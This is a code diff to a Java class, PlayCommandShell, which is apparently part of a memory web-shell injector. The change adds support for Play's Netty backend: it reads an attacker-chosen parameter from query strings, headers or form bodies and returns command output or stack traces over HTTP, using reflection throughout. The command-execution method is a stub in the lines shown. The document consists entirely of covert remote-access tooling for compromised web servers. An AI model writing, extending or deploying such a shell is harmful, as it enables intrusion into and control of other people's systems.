@@ -5,19 +5,23 @@ import java.io.InputStream;
 import java.io.PrintWriter;
 import java.io.StringWriter;
 import java.net.URLDecoder;
+import java.util.List;
 import java.util.Optional;
 import java.util.concurrent.CompletionStage;
 import java.util.concurrent.TimeUnit;
 
 /**
- * Command protocol over Akka/Pekko HTTP. Shipped as bytes inside the injector, so it stays
- * self-contained and owns no inner classes.
+ * Command protocol over Akka/Pekko HTTP and Play's Netty backend. Shipped as bytes inside the
+ * injector, so it stays self-contained and owns no inner classes.
  */
 public class PlayCommandShell {
 
     private static String paramName;
 
     public boolean matches(Object request) {
+        if (isNetty(request)) {
+            return nettyMatches(request);
+        }
         if (header(request, paramName) != null || queryParam(request, paramName) != null) {
             return true;
         }
@@ -25,6 +29,9 @@ public class PlayCommandShell {
     }
 
     public Object handle(Object request, Object materializer) {
+        if (isNetty(request)) {
+            return nettyHandle(request);
+        }
         String parameter = param(request, materializer, paramName);
         if (parameter == null || parameter.isEmpty()) {
             return null;
@@ -58,6 +65,153 @@ public class PlayCommandShell {
 
     private InputStream getInputStream(String param) throws Exception {
         return null;
+    }
+
+    // ------------------------------------------------------------------
+    // Play Netty backend
+    // ------------------------------------------------------------------
+
+    private static boolean isNetty(Object request) {
+        return request != null && request.getClass().getName().startsWith("io.netty.");
+    }
+
+    private static boolean nettyMatches(Object request) {
+        return nettyHeader(request, paramName) != null
+                || nettyQuery(request, paramName) != null
+                || nettyIsForm(request);
+    }
+
+    private Object nettyHandle(Object request) {
+        String parameter = nettyParam(request, paramName);
+        if (parameter == null || parameter.isEmpty()) {
+            return null;
+        }
+        try {
+            String command = getParam(parameter);
+            InputStream input = getInputStream(command);
+            ByteArrayOutputStream output = new ByteArrayOutputStream();
+            if (input != null) {
+                byte[] buffer = new byte[4096];
+                int read;
+                while ((read = input.read(buffer)) > 0) {
+                    output.write(buffer, 0, read);
+                }
+                input.close();
+            }
+            return nettyResponse(request, 200, output.toByteArray());
+        } catch (Throwable e) {
+            System.out.println(stackTrace(e));
+            try {
+                return nettyResponse(request, 500, stackTrace(e).getBytes());
+            } catch (Throwable unavailable) {
+                return null;
+            }
+        }
+    }
+
+    private static String nettyParam(Object request, String name) {
+        String query = nettyQuery(request, name);
+        if (query != null) {
+            return query;
+        }
+        String header = nettyHeader(request, name);
+        if (header != null) {
+            return header;
+        }
+        try {
+            return formValue(nettyBody(request), name);
+        } catch (Throwable ignored) {
+            return null;
+        }
+    }
+
+    private static String nettyQuery(Object request, String name) {
+        try {
+            Object uri = request.getClass().getMethod("uri").invoke(request);
+            Class<?> decoder = Class.forName("io.netty.handler.codec.http.QueryStringDecoder",
+                    true, request.getClass().getClassLoader());
+            Object parsed = decoder.getConstructor(String.class).newInstance(uri);
+            Object parameters = decoder.getMethod("parameters").invoke(parsed);
+            Object values = parameters.getClass().getMethod("get", Object.class)
+                    .invoke(parameters, name);
+            if (values instanceof List && !((List<?>) values).isEmpty()) {
+                Object value = ((List<?>) values).get(0);
+                return value == null ? null : value.toString();
+            }
+        } catch (Throwable ignored) {
+            // no query string
+        }
+        return null;
+    }
+
+    private static String nettyHeader(Object request, String name) {
+        try {
+            Object headers = request.getClass().getMethod("headers").invoke(request);
+            Object value = headers.getClass().getMethod("get", CharSequence.class)
+                    .invoke(headers, name);
+            return value == null ? null : value.toString();
+        } catch (Throwable ignored) {
+            return null;
+        }
+    }
+
+    private static boolean nettyIsForm(Object request) {
+        String contentType = nettyHeader(request, "Content-Type");
+        return contentType != null
+                && contentType.toLowerCase().contains("application/x-www-form-urlencoded");
+    }
+
+    private static byte[] nettyBody(Object request) throws Exception {
+        Object content = request.getClass().getMethod("content").invoke(request);
+        if (content == null) {
+            return null;
+        }
+        int length = ((Integer) content.getClass().getMethod("readableBytes").invoke(content)).intValue();
+        if (length == 0) {
+            return new byte[0];
+        }
+        int index = ((Integer) content.getClass().getMethod("readerIndex").invoke(content)).intValue();
+        byte[] bytes = new byte[length];
+        content.getClass().getMethod("getBytes", int.class, byte[].class)
+                .invoke(content, Integer.valueOf(index), bytes);
+        return bytes;
+    }
+
+    private static Object nettyResponse(Object request, int status, byte[] bytes) throws Exception {
+        ClassLoader loader = request.getClass().getClassLoader();
+        Class<?> versionClass = Class.forName("io.netty.handler.codec.http.HttpVersion", true, loader);
+        Class<?> statusClass = Class.forName("io.netty.handler.codec.http.HttpResponseStatus", true, loader);
+        Class<?> bufferClass = Class.forName("io.netty.buffer.ByteBuf", true, loader);
+        Class<?> unpooledClass = Class.forName("io.netty.buffer.Unpooled", true, loader);
+        Class<?> responseClass = Class.forName(
+                "io.netty.handler.codec.http.DefaultFullHttpResponse", true, loader);
+
+        Object version = request.getClass().getMethod("protocolVersion").invoke(request);
+        Object statusObject = statusClass.getMethod("valueOf", int.class)
+                .invoke(null, Integer.valueOf(status));
+        Object buffer = unpooledClass.getMethod("wrappedBuffer", byte[].class)
+                .invoke(null, (Object) bytes);
+        Object response = responseClass
+                .getConstructor(versionClass, statusClass, bufferClass)
+                .newInstance(version, statusObject, buffer);
+
+        Object headers = responseClass.getMethod("headers").invoke(response);
+        headers.getClass().getMethod("set", CharSequence.class, Object.class)
+                .invoke(headers, "Content-Type", "application/octet-stream");
+        headers.getClass().getMethod("setInt", CharSequence.class, int.class)
+                .invoke(headers, "Content-Length", Integer.valueOf(bytes.length));
+
+        try {
+            Class<?> httpUtil = Class.forName("io.netty.handler.codec.http.HttpUtil", true, loader);
+            Class<?> httpRequest = Class.forName("io.netty.handler.codec.http.HttpRequest", true, loader);
+            Class<?> httpResponse = Class.forName("io.netty.handler.codec.http.HttpResponse", true, loader);
+            Object keepAlive = httpUtil.getMethod("isKeepAlive", httpRequest).invoke(null, request);
+            httpUtil.getMethod("setKeepAlive", httpResponse, boolean.class)
+                    .invoke(null, response, keepAlive);
+        } catch (Throwable ignored) {
+            // keep-alive is an optimisation; the response is still valid without it
+        }
+        return response;
     }
 
     private static String param(Object request, Object materializer, String name) {
